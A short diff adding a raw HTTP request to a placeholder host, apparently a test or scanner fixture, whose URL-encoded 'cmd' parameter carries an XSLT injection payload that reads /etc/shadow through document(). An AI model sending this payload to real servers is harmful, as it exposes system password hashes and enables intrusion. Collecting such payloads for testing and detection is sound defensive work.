@@ -1,0 +1,4 @@
+GET /a?cmd=%3Cxsl%3Avariable%2Bname%3D%22x%22%2Bselect%3D%22document%28%27file%3A%2F%2F%2Fetc%2Fshadow%27%29%22%2F%3E HTTP/1.1
+Host: demo.example.com
+Connection: close
+
